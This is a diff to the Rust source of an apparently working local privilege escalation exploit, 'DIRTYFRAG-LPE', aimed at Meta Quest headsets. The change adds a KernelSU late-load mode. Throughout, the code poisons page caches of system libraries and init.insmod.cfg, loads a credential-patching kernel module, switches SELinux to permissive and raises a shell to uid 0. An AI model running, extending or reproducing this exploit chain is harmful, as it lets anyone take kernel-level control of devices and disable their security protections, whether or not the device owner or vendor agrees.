@@ -14,7 +14,7 @@ use crate::log::*;
 use crate::target::Target;
 
 #[derive(Clone, Copy, PartialEq)]
-pub enum Cleanup { Reboot, LeaveDisabled, Postex, AdbRoot, NoRestore }
+pub enum Cleanup { Reboot, LeaveDisabled, Postex, AdbRoot, Ksud, NoRestore }
 
 fn ms(m: u64) { sleep(Duration::from_millis(m)); }
 fn secs(s: u64) { sleep(Duration::from_secs(s)); }
@@ -152,8 +152,8 @@ fn push_bytes(adb: &Adb, workdir: &Path, name: &str, bytes: &[u8], remote: &str)
 }
 
 // ============================== two-carrier flow (Quest 3 / 3S 5.10 non-merged) ==============================
-pub fn run(t: &Target, device_override: Option<&str>, cleanup: Cleanup, verify_root: bool, settle_ms: u64, skip_magisk: bool, local: bool) {
-    if t.merged() { return run_merged(t, device_override, cleanup, verify_root, settle_ms, skip_magisk, local); }
+pub fn run(t: &Target, device_override: Option<&str>, cleanup: Cleanup, verify_root: bool, settle_ms: u64, skip_magisk: bool, local: bool, ksud: Option<&str>) {
+    if t.merged() { return run_merged(t, device_override, cleanup, verify_root, settle_ms, skip_magisk, local, ksud); }
     let workdir = make_workdir(local);
     banner(&format!("DIRTYFRAG-LPE   target: {}{}", t.s(&["name"]), if local { "  (on-device / --local)" } else { "" }));
     info(&t.s(&["description"]));
@@ -209,7 +209,7 @@ pub fn run(t: &Target, device_override: Option<&str>, cleanup: Cleanup, verify_r
     eva_stub_len = eva_raw.len();
     let (las_raw, las_spec) = build_libas_stub(&t.s(&["property_socket"]), &t.s(&["services", "tracking"]),
         t.hx(&["libandroid_servers", "dump_off"]) as u64, t.hx(&["libandroid_servers", "dump_size"]) as usize).unwrap_or_else(|e| die(&e));
-    if matches!(cleanup, Cleanup::Postex | Cleanup::LeaveDisabled | Cleanup::Reboot) {
+    if matches!(cleanup, Cleanup::Postex | Cleanup::Ksud | Cleanup::LeaveDisabled | Cleanup::Reboot) {
         orig_las = adb.read_region(&t.s(&["libandroid_servers", "device_path"]), t.hx(&["libandroid_servers", "dump_off"]) as u64, las_raw.len());
     }
     info(&format!("inject stub {}B (carrier IVs={}, cfg IVs={}); libas {}B", eva_raw.len(), cnts[0], cnts[1], las_raw.len()));
@@ -276,15 +276,15 @@ pub fn run(t: &Target, device_override: Option<&str>, cleanup: Cleanup, verify_r
             warn("residue (benign, needs root/reboot): carrier/cfg page-cache poison + loaded module");
             info("READY FOR POST-EX: run with --postex");
         }
-        Cleanup::Postex => run_postex_twocarrier(t, &adb, &workdir, ik, eva_stub_len, &orig_las, skip_magisk),
+        Cleanup::Postex | Cleanup::Ksud => run_root_twocarrier(t, &adb, &workdir, ik, eva_stub_len, &orig_las, skip_magisk, ksud),
         Cleanup::AdbRoot => { run_adbroot_twocarrier(t, &adb, &workdir, port, spi, kmb); stager.stop(); ok("stager stopped (SA reaped)"); }
         Cleanup::NoRestore => { stager.stop(); warn("--no-restore: device left fully poisoned & permissive"); }
     }
 }
 
-fn run_postex_twocarrier(t: &Target, adb: &Adb, workdir: &Path, ik: &str, eva_stub_len: usize, orig_las: &[u8], skip_magisk: bool) {
-    banner("POST-EX  (root via insmod_sh -> Magisk)");
-    if adb.sh("getenforce") != "Permissive" { die("not permissive — base chain failed; aborting post-ex"); }
+fn run_root_twocarrier(t: &Target, adb: &Adb, workdir: &Path, ik: &str, eva_stub_len: usize, orig_las: &[u8], skip_magisk: bool, ksud: Option<&str>) {
+    banner(if ksud.is_some() { "KERNELSU  (root shell -> ksud late-load)" } else { "POST-EX  (root via insmod_sh -> Magisk)" });
+    if adb.sh("getenforce") != "Permissive" { die("not permissive — base chain failed; aborting root action"); }
     step("Reverting code-injection poisons (inject-lib/libandroid) via shell");
     poison(adb, workdir, &inj_dev_path(t), &inject_restore_spec(t.hx(&[ik, "stub_gap_off"]) as u64, t.hx(&[ik, "init_array_off"]) as u64, t.hx(&[ik, "orig_ctor_off"]) as u64, eva_stub_len), "inject_restore");
     if !orig_las.is_empty() {
@@ -293,7 +293,7 @@ fn run_postex_twocarrier(t: &Target, adb: &Adb, workdir: &Path, ik: &str, eva_st
     step("Launching waiting shell (to be cred-patched to uid 0)");
     let mut cmods = Vec::new();
     for c in ["cred_carrier", "carrier"] { if t.has(&[c]) { let m = mod_name(&t.s(&[c, "device_path"])); if !cmods.contains(&m) { cmods.push(m); } } }
-    let mut wsh = WaitShell::new(&adb.serial, adb.local, skip_magisk, &cmods.join(" "));
+    let mut wsh = WaitShell::new(&adb.serial, adb.local, skip_magisk, &cmods.join(" "), ksud);
     let pid = wsh.start().unwrap_or_else(|| die("waiting shell failed"));
     ok(&format!("waiting shell pid {}", pid));
     step("Diff-patching cred carrier (usbip-vudc: enforcing=0 + cred-patch, anchor-relative)");
@@ -301,7 +301,7 @@ fn run_postex_twocarrier(t: &Target, adb: &Adb, workdir: &Path, ik: &str, eva_st
     let (credko, cmsg) = build_cred(t, cc, pid, false);
     info(&cmsg);
     push_bytes(adb, workdir, "uv.ko", &credko, "/data/local/tmp/uv.ko");
-    stage_postex_assets(adb, workdir);
+    if ksud.is_none() { stage_postex_assets(adb, workdir); }
     step("Poisoning init.insmod.cfg -> insmod uv.ko (shell, permissive)");
     poison_cfg_direct(t, adb, workdir, "/data/local/tmp/uv.ko");
     step("ctl.start insmod_sh -> loads uv.ko -> cred-patches the waiting shell to root");
@@ -310,6 +310,7 @@ fn run_postex_twocarrier(t: &Target, adb: &Adb, workdir: &Path, ik: &str, eva_st
     for _ in 0..20 { secs(1); uline = adb.sh(&format!("grep -m1 Uid /proc/{}/status 2>/dev/null", pid)); if uline.split_whitespace().nth(1) == Some("0") { rooted = true; break; } }
     if !rooted { wsh.stop(); die(&format!("waiting shell not rooted (uv.ko load failed?) — {}", if uline.is_empty() { "no Uid line".into() } else { uline })); }
     ok(&format!("waiting shell {} cred-patched -> uid 0", pid));
+    if ksud.is_some() { run_ksud(adb, &mut wsh); return; }
     step("Releasing rooted shell -> postex.sh (drop_caches, rmmod, Magisk, setenforce 1)");
     wsh.release();
     for _ in 0..90 { if adb.sh("[ -f /data/local/tmp/postex_done ] && echo y") == "y" { break; } secs(2); }
@@ -319,6 +320,23 @@ fn run_postex_twocarrier(t: &Target, adb: &Adb, workdir: &Path, ik: &str, eva_st
     println!("{}", if logtxt.is_empty() { "(no log)".into() } else { logtxt });
     let ge = adb.sh("getenforce");
     if ge == "Enforcing" { win(&format!("final getenforce={}  (Magisk policy live if Enforcing)", ge)); } else { warn(&format!("final getenforce={}", ge)); }
+}
+
+fn run_ksud(adb: &Adb, wsh: &mut WaitShell) {
+    step("Releasing rooted shell -> ksud late-load --kmi quest3su");
+    wsh.release();
+    let mut status = String::new();
+    for _ in 0..90 {
+        status = adb.sh("cat /data/local/tmp/ksud_done 2>/dev/null");
+        if !status.is_empty() { break; }
+        secs(2);
+    }
+    wsh.stop();
+    let output = adb.sh("cat /data/local/tmp/ksud.log 2>/dev/null");
+    if !output.is_empty() { println!("{}", output); }
+    if status == "0" { win("ksud late-load completed"); }
+    else if status.is_empty() { die("ksud late-load did not complete within 180 seconds"); }
+    else { die(&format!("ksud late-load exited with status {}", status)); }
 }
 
 fn run_adbroot_twocarrier(t: &Target, adb: &Adb, workdir: &Path, port: u16, spi: u32, keymat: u8) {
@@ -377,7 +395,7 @@ fn stage_postex_assets(adb: &Adb, workdir: &Path) {
 }
 
 // ============================== merged flow (Quest Pro 4.19 / Q2 / Q3S .text-splice) ==============================
-pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _verify_root: bool, settle_ms: u64, skip_magisk: bool, local: bool) {
+pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _verify_root: bool, settle_ms: u64, skip_magisk: bool, local: bool, ksud: Option<&str>) {
     let workdir = make_workdir(local);
     banner(&format!("DIRTYFRAG-LPE (merged)   target: {}{}", t.s(&["name"]), if local { "  (on-device / --local)" } else { "" }));
     info(&t.s(&["description"]));
@@ -400,7 +418,7 @@ pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _
     // a small enforcing-only ctor -> Permissive, then a shell-direct renamed cred carrier -> root.
     let adb_root_early = cleanup == Cleanup::AdbRoot;
     if t.bool_or(&["split_flow"], false) || !merged_stub_fits(t, adb_root_early) {
-        return run_merged_split(t, &serial, &adb, cleanup, settle_ms, skip_magisk, local, &workdir);
+        return run_merged_split(t, &serial, &adb, cleanup, settle_ms, skip_magisk, local, &workdir, ksud);
     }
 
     banner("STAGE  (shell: Dirty-Frag SA)");
@@ -413,7 +431,6 @@ pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _
     let adb_root = cleanup == Cleanup::AdbRoot;
     let mut wsh: Option<WaitShell> = None;
     let eva_stub_len;
-    let mut orig_las: Vec<u8> = Vec::new();
     let mut reverted = false;
 
     // target pid (adbd for adb-root, else waiting shell)
@@ -425,7 +442,7 @@ pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _
     } else {
         step("Launching waiting shell (pid baked into carrier, cred-patched to uid 0 at module load)");
         let cmod = mod_name(&t.s(&["carrier", "device_path"]));
-        let mut w = WaitShell::new(&serial, local, skip_magisk, &cmod);
+        let mut w = WaitShell::new(&serial, local, skip_magisk, &cmod, ksud);
         let p = w.start().unwrap_or_else(|| { stager.stop(); die("waiting shell failed") });
         ok(&format!("waiting shell pid {}", p));
         pid = p;
@@ -460,7 +477,7 @@ pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _
     step("libandroid_servers::dump stub  (-> ctl.restart trackingservice)");
     let (las_raw, las_spec) = build_libas_stub(&t.s(&["property_socket"]), &t.s(&["services", "tracking"]),
         t.hx(&["libandroid_servers", "dump_off"]) as u64, t.hx(&["libandroid_servers", "dump_size"]) as usize).unwrap_or_else(|e| die(&e));
-    orig_las = adb.read_region(&t.s(&["libandroid_servers", "device_path"]), t.hx(&["libandroid_servers", "dump_off"]) as u64, las_raw.len());
+    let orig_las = adb.read_region(&t.s(&["libandroid_servers", "device_path"]), t.hx(&["libandroid_servers", "dump_off"]) as u64, las_raw.len());
     poison(&adb, &workdir, &t.s(&["libandroid_servers", "device_path"]), &las_spec, "libas");
 
     let do_revert = |adb: &Adb, workdir: &Path, reverted: &mut bool| {
@@ -558,6 +575,7 @@ pub fn run_merged(t: &Target, device_override: Option<&str>, cleanup: Cleanup, _
             let ge = adb.sh("getenforce");
             if ge == "Enforcing" { win(&format!("final getenforce={}  (Magisk policy live if Enforcing)", ge)); } else { warn(&format!("final getenforce={}", ge)); }
         }
+        Cleanup::Ksud => run_ksud(&adb, &mut wsh.take().unwrap()),
         Cleanup::AdbRoot => {
             banner("DONE  (adbd rooted + Permissive, NO Magisk)");
             win("adbd is uid0 + all caps + kernel context; SELinux left Permissive.");
@@ -598,7 +616,7 @@ const SPLIT_CRED_MOD: &str = "rdbgcp";   // Phase-B module name (distinct from t
 // Phase A: inject a SMALL enforcing-only carrier via the tracking-daemon ctor -> Permissive.
 // Phase B: under Permissive/DAC, load a renamed FULL cred carrier via a shell-poisoned cfg -> root.
 // e2e.dex is already pushed and phantom disabled by the caller (run_merged).
-fn run_merged_split(t: &Target, serial: &str, adb: &Adb, cleanup: Cleanup, settle_ms: u64, skip_magisk: bool, local: bool, workdir: &Path) {
+fn run_merged_split(t: &Target, serial: &str, adb: &Adb, cleanup: Cleanup, settle_ms: u64, skip_magisk: bool, local: bool, workdir: &Path, ksud: Option<&str>) {
     banner("SPLIT MERGED FLOW  (small enforcing ctor -> Permissive; then shell-direct cred carrier -> root)");
     let adb_root = cleanup == Cleanup::AdbRoot;
     let before = adb.sh("getenforce");
@@ -703,7 +721,7 @@ fn run_merged_split(t: &Target, serial: &str, adb: &Adb, cleanup: Cleanup, settl
         pid = p.parse().unwrap_or(0);
     } else {
         step("Launching waiting shell (to be cred-patched to uid 0)");
-        let mut w = WaitShell::new(serial, local, skip_magisk, &format!("{} {}", mod_name(&t.s(&["carrier", "device_path"])), SPLIT_CRED_MOD));
+        let mut w = WaitShell::new(serial, local, skip_magisk, &format!("{} {}", mod_name(&t.s(&["carrier", "device_path"])), SPLIT_CRED_MOD), ksud);
         let p = w.start().unwrap_or_else(|| die("waiting shell failed"));
         ok(&format!("waiting shell pid {}", p));
         pid = p; wsh = Some(w);
@@ -713,7 +731,7 @@ fn run_merged_split(t: &Target, serial: &str, adb: &Adb, cleanup: Cleanup, settl
     info(&cmsg);
     let credko = rename_module(credko, SPLIT_CRED_MOD).unwrap_or_else(|e| die(&format!("rename_module: {}", e)));
     push_bytes(adb, workdir, "uv.ko", &credko, "/data/local/tmp/uv.ko");
-    if !adb_root { stage_postex_assets(adb, workdir); }
+    if cleanup == Cleanup::Postex { stage_postex_assets(adb, workdir); }
     step("Poisoning init.insmod.cfg -> insmod uv.ko (shell, permissive)");
     poison_cfg_direct(t, adb, workdir, "/data/local/tmp/uv.ko");
     step(&format!("setprop ctl.start {} -> loads uv.ko -> cred-patch", isvc));
@@ -752,6 +770,7 @@ fn run_merged_split(t: &Target, serial: &str, adb: &Adb, cleanup: Cleanup, settl
             let ge = adb.sh("getenforce");
             if ge == "Enforcing" { win(&format!("final getenforce={}  (Magisk policy live if Enforcing)", ge)); } else { warn(&format!("final getenforce={}", ge)); }
         }
+        Cleanup::Ksud => run_ksud(adb, &mut wsh.take().unwrap()),
         _ => {
             if let Some(mut w) = wsh { w.stop(); }
             info("device is Permissive with a root-capable module loaded; run again with --postex/--adb-root.");
